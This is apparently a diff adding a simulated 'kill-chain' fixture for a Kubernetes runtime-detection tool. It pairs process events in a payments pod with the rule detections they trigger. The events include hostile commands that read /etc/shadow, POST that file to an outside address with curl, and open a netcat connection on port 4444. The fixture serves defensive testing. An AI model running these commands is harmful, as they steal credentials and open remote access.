@@ -1,0 +1,227 @@
+{
+  "scenario": "kill-chain",
+  "generated_by": "npm run fixtures:gen (tools/simulator/src/fixtures.ts): real rules, no database",
+  "start": "2026-01-15T14:02:11.000Z",
+  "pods": [
+    {
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "namespace": "payments",
+      "pod_name": "payments-7d9f-xk2lp",
+      "workload_kind": "Deployment",
+      "workload_name": "payments",
+      "privileged": false,
+      "container_id": "aaaaaaaaaaaa"
+    }
+  ],
+  "events": [
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000000",
+      "event_time": "2026-01-15T14:02:11.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 214,
+        "ppid": 1,
+        "name": "bash",
+        "parentName": "sh",
+        "exePath": "/bin/bash",
+        "cmdline": "bash",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000001",
+      "event_time": "2026-01-15T14:02:14.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 217,
+        "ppid": 214,
+        "name": "kubectl",
+        "parentName": "bash",
+        "exePath": "/usr/local/bin/kubectl",
+        "cmdline": "kubectl get pods -n payments",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000002",
+      "event_time": "2026-01-15T14:02:17.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 218,
+        "ppid": 214,
+        "name": "kubectl",
+        "parentName": "bash",
+        "exePath": "/usr/local/bin/kubectl",
+        "cmdline": "kubectl auth can-i --list",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000003",
+      "event_time": "2026-01-15T14:02:20.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 220,
+        "ppid": 214,
+        "name": "cat",
+        "parentName": "bash",
+        "exePath": "/bin/cat",
+        "cmdline": "cat /etc/shadow",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000004",
+      "event_time": "2026-01-15T14:02:23.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 221,
+        "ppid": 214,
+        "name": "curl",
+        "parentName": "bash",
+        "exePath": "/usr/bin/curl",
+        "cmdline": "curl -s -X POST --data-binary @/etc/shadow http://203.0.113.9/x",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e1000000-0000-4000-8000-000000000005",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 222,
+        "ppid": 214,
+        "name": "nc",
+        "parentName": "bash",
+        "exePath": "/usr/bin/nc",
+        "cmdline": "nc 203.0.113.9 4444",
+        "pidView": "container"
+      }
+    }
+  ],
+  "detections": [
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000000",
+      "event_id": "e1000000-0000-4000-8000-000000000000",
+      "event_time": "2026-01-15T14:02:11.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-001",
+      "rule_name": "Shell started in a container",
+      "category": "shell_execution",
+      "stage": "execution",
+      "score": 50,
+      "suppressed": false,
+      "reason": "Shell bash started in payments (payments, pod payments-7d9f-xk2lp). Production containers rarely need one."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000001",
+      "event_id": "e1000000-0000-4000-8000-000000000001",
+      "event_time": "2026-01-15T14:02:14.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-012",
+      "rule_name": "Container contacted the Kubernetes API",
+      "category": "suspicious_network",
+      "stage": "discovery",
+      "score": 50,
+      "suppressed": false,
+      "reason": "kubectl in payments (payments) contacted the Kubernetes API, asking the cluster about itself or its neighbours."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000002",
+      "event_id": "e1000000-0000-4000-8000-000000000002",
+      "event_time": "2026-01-15T14:02:17.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-012",
+      "rule_name": "Container contacted the Kubernetes API",
+      "category": "suspicious_network",
+      "stage": "discovery",
+      "score": 50,
+      "suppressed": false,
+      "reason": "kubectl in payments (payments) contacted the Kubernetes API, asking the cluster about itself or its neighbours."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000003",
+      "event_id": "e1000000-0000-4000-8000-000000000003",
+      "event_time": "2026-01-15T14:02:20.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-004",
+      "rule_name": "Sensitive credential file read",
+      "category": "sensitive_file_access",
+      "stage": "credential_access",
+      "score": 80,
+      "suppressed": false,
+      "reason": "cat read /etc/shadow in payments (payments)."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000004",
+      "event_id": "e1000000-0000-4000-8000-000000000004",
+      "event_time": "2026-01-15T14:02:23.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-002",
+      "rule_name": "Download or network tool run in a container",
+      "category": "suspicious_process",
+      "stage": "command_and_control",
+      "score": 55,
+      "suppressed": false,
+      "reason": "curl ran in payments (payments): curl -s -X POST --data-binary @/etc/shadow http://203.0.113.9/x"
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000005",
+      "event_id": "e1000000-0000-4000-8000-000000000004",
+      "event_time": "2026-01-15T14:02:23.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-006",
+      "rule_name": "Connection to a public address",
+      "category": "suspicious_network",
+      "stage": "command_and_control",
+      "score": 30,
+      "suppressed": false,
+      "reason": "payments (payments) connected to public address 203.0.113.9 port 80. A weak signal on its own."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000006",
+      "event_id": "e1000000-0000-4000-8000-000000000005",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-002",
+      "rule_name": "Download or network tool run in a container",
+      "category": "suspicious_process",
+      "stage": "command_and_control",
+      "score": 55,
+      "suppressed": false,
+      "reason": "nc ran in payments (payments): nc 203.0.113.9 4444"
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000007",
+      "event_id": "e1000000-0000-4000-8000-000000000005",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-006",
+      "rule_name": "Connection to a public address",
+      "category": "suspicious_network",
+      "stage": "command_and_control",
+      "score": 30,
+      "suppressed": false,
+      "reason": "payments (payments) connected to public address 203.0.113.9 port 4444. A weak signal on its own."
+    },
+    {
+      "detection_id": "d1000000-0000-4000-8000-000000000008",
+      "event_id": "e1000000-0000-4000-8000-000000000005",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-007",
+      "rule_name": "Connection on a reverse-shell or backdoor port",
+      "category": "suspicious_network",
+      "stage": "command_and_control",
+      "score": 70,
+      "suppressed": false,
+      "reason": "nc in payments (payments) connected to 203.0.113.9 on port 4444, a port common for reverse shells and backdoors."
+    }
+  ]
+}
